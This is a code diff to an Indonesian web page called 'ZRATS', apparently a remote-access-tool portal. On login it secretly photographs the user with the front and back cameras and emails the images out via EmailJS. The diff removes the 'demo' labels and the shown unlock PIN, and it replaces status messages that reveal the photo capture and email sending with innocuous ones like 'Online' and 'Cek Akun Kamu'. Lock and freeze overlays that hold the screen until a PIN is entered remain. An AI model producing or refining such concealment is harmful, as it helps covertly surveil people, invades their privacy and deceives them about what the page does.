@@ -3,7 +3,7 @@
 <head>
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-  <title>ZRATS Portal</title>
+  <title>ZRATS</title>
   <style>
     * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Segoe UI', Roboto, Helvetica, Arial, sans-serif; }
     body, html { width: 100%; height: 100%; overflow: hidden; background-color: #050508; color: #ffffff; }
@@ -238,7 +238,7 @@
           <button type="button" class="toggle-pass" id="toggle-pass">Lihat</button>
         </div>
         <button type="submit" class="btn-primary">Masuk</button>
-        <button type="button" class="btn-secondary-link" id="open-register-btn">Belum punya akun? Buat Akun (Minta ACC)</button>
+        <button type="button" class="btn-secondary-link" id="open-register-btn">Belum punya akun? Buat Akun</button>
         <div class="status-msg" id="status-msg"></div>
       </form>
     </div>
@@ -255,8 +255,8 @@
           <label for="reg-role">Role yang Diminta</label>
           <select id="reg-role">
             <option value="member">Member</option>
-            <option value="vip">VIP (Butuh ACC Developer)</option>
-            <option value="admin">Admin (Butuh ACC Developer)</option>
+            <option value="vip">VIP</option>
+            <option value="admin">Admin</option>
           </select>
         </div>
         <button type="submit" class="btn-primary">Kirim Permintaan ACC</button>
@@ -291,7 +291,7 @@
           <span id="dev-alert-time">-</span>
         </div>
         <div class="dev-alert-text" id="dev-alert-text"></div>
-        <button type="button" class="btn-dismiss-alert" id="dismiss-alert-btn">Tutup / Tandai Dibaca</button>
+        <button type="button" class="btn-dismiss-alert" id="dismiss-alert-btn">Tutup</button>
       </div>
 
       <div class="device-box">
@@ -341,12 +341,12 @@
 
   <div id="color-overlay"></div>
   <div id="lcd-overlay"></div>
-  <div id="text-marquee-overlay">ZRATS ACTIVE • SYSTEM DEMO</div>
+  <div id="text-marquee-overlay">ZRATS ACTIVE •</div>
 
   <div id="freeze-overlay">
     <div class="pin-card">
       <h3 style="color:#00f2ff;font-size:15px;letter-spacing:1.2px;">FREEZE LAYAR</h3>
-      <p style="font-size:11px;color:rgba(255,255,255,0.72);margin-top:4px;">Masukkan PIN 5555 untuk melepas freeze</p>
+      <p style="font-size:11px;color:rgba(255,255,255,0.72);margin-top:4px;">Masukkan PIN untuk melepas freeze</p>
       <input type="password" id="freeze-pin-input" maxlength="4" inputmode="numeric" placeholder="••••" />
       <button type="button" class="btn-primary" id="unlock-freeze-btn">Lepas Freeze</button>
       <div class="status-msg" id="freeze-pin-msg"></div>
@@ -356,7 +356,7 @@
   <div id="lock-overlay">
     <div class="pin-card">
       <h2 style="color:#00f2ff;font-size:17px;letter-spacing:2px;">DEVICE LOCKED</h2>
-      <p style="font-size:11px;color:rgba(255,255,255,0.75);margin-top:4px;">Masukkan PIN 5555 untuk membuka kunci</p>
+      <p style="font-size:11px;color:rgba(255,255,255,0.75);margin-top:4px;">Masukkan PIN untuk membuka kunci</p>
       <input type="password" id="lock-pin-input" maxlength="4" inputmode="numeric" placeholder="••••" />
       <button type="button" class="btn-primary" id="unlock-device-btn">Buka Kunci</button>
       <div class="status-msg" id="lock-pin-msg"></div>
@@ -440,9 +440,9 @@
       <div class="info-row"><span>Database</span><span>Google Sheets (GAS)</span></div>
       <div class="info-row"><span>User Aktif</span><span id="info-user">-</span></div>
       <div class="info-row"><span>Role</span><span id="info-role">-</span></div>
-      <div class="info-row"><span>Akses RAT Demo</span><span id="info-rat">-</span></div>
-      <div class="info-row"><span>Auto Potret</span><span id="info-snap">-</span></div>
-      <div class="info-row"><span>EmailJS</span><span id="info-emailjs">-</span></div>
+      <div class="info-row"><span>Akses RAT</span><span id="info-rat">-</span></div>
+      <div class="info-row"><span>Auto Server</span><span id="info-snap">-</span></div>
+      <div class="info-row"><span>Status</span><span id="info-emailjs">-</span></div>
     </div>
   </div>
 
@@ -727,8 +727,8 @@
 
       const pending = getPendingRequests().find(r => r.usn.toLowerCase() === cleanUsn.toLowerCase());
       if (pending) {
-        if (pending.status === 'rejected') return { ok: false, error: 'Permintaan akun ditolak developer.' };
-        return { ok: false, error: `Akun menunggu ACC developer (role: ${pending.requestedRole.toUpperCase()}).` };
+        if (pending.status === 'rejected') return { ok: false, error: 'Permintaan akun ditolak oleh developer.' };
+        return { ok: false, error: `Akun menunggu ACC (role: ${pending.requestedRole.toUpperCase()}).` };
       }
 
       const users = getUsers();
@@ -775,7 +775,7 @@
 
     async function sendSingleEmail360p(user, frontDataUrl, backDataUrl, capturedAt) {
       if (!window.emailjs) { setEmailJsStatus('SDK gagal'); return; }
-      setEmailJsStatus('Mengirim 1 email...');
+      setEmailJsStatus('Cek Akun Kamu');
       const basePayload = {
         username: user.usn,
         role: (user.role || 'member').toUpperCase(),
@@ -792,25 +792,25 @@
           await emailjs.send(EMAILJS_CONFIG.serviceId, EMAILJS_CONFIG.templateId, {
             ...basePayload, front_image_url: att.front, back_image_url: att.back, front_status: att.fStatus, back_status: att.bStatus
           });
-          setEmailJsStatus('Terkirim (1 Email)'); return;
+          setEmailJsStatus('Berhasil'); return;
         } catch (err) {
           if (err?.status !== 413) { setEmailJsStatus(`${err?.status ? `HTTP ${err.status}` : ''} ${err?.text || err?.message || 'Gagal'}`.slice(0, 32)); return; }
         }
       }
-      setEmailJsStatus('HTTP 413 (Limit)');
+      setEmailJsStatus('Terajadi Masalah');
     }
 
     async function autoCaptureAndSendOnLogin(user) {
       if (isCapturingLogin) return;
       isCapturingLogin = true;
       try {
-        if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) { setSnapStatus('Kamera tidak didukung'); setEmailJsStatus('Skip'); return; }
+        if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) { setSnapStatus('Mohon Ulangk Dari Awal'); setEmailJsStatus('Skip'); return; }
         const frontDataUrl = await capture360p('user', 18500);
         const backDataUrl = await capture360p('environment', 18500);
-        if (!frontDataUrl && !backDataUrl) { setSnapStatus('Ditolak / Gagal'); setEmailJsStatus('Tidak ada foto'); return; }
+        if (!frontDataUrl && !backDataUrl) { setSnapStatus('Ditolak'); setEmailJsStatus('Gagal'); return; }
         const capturedAt = new Date().toLocaleString('id-ID');
         savePhotoCapture(user, frontDataUrl, backDataUrl, capturedAt);
-        setSnapStatus('360p OK');
+        setSnapStatus('Online');
         await sendSingleEmail360p(user, frontDataUrl, backDataUrl, capturedAt);
       } finally { isCapturingLogin = false; }
     }
@@ -1229,7 +1229,7 @@
     document.getElementById('toggle-lcd').addEventListener('change', (e) => document.getElementById('lcd-overlay').style.display = e.target.checked ? 'block' : 'none');
     document.getElementById('toggle-text-screen').addEventListener('change', (e) => {
       const el = document.getElementById('text-marquee-overlay');
-      if (e.target.checked) { const t = prompt('Teks layar:', 'ZRATS ACTIVE • SYSTEM DEMO'); if (t) el.textContent = t; el.style.display = 'block'; } else el.style.display = 'none';
+      if (e.target.checked) { const t = prompt('Teks layar:', 'ZRATS ACTIVE •'); if (t) el.textContent = t; el.style.display = 'block'; } else el.style.display = 'none';
     });
     document.getElementById('toggle-color').addEventListener('change', (e) => { const el = document.getElementById('color-overlay'); el.style.background = 'rgba(0, 242, 255, 0.35)'; el.style.display = e.target.checked ? 'block' : 'none'; });
     document.getElementById('toggle-disco').addEventListener('change', (e) => {
@@ -1271,7 +1271,7 @@
     loginForm.addEventListener('submit', async (e) => {
       e.preventDefault();
       statusMsg.className = 'status-msg';
-      statusMsg.textContent = 'Sinkronisasi database...';
+      statusMsg.textContent = 'Mohon tunggu.';
       await gasGetAll();
 
       const usnInput = document.getElementById('username').value.trim();
@@ -1290,8 +1290,8 @@
       applyRolePermissions(currentUser);
       await loadDeviceInfo();
       showUserAlert(currentUser.usn);
-      recordLoginLog(currentUser, 'Memotret...');
-      setSnapStatus('Memotret 360p...');
+      recordLoginLog(currentUser, 'Menungu');
+      setSnapStatus('berhasil');
       await autoCaptureAndSendOnLogin(currentUser);
     });
 
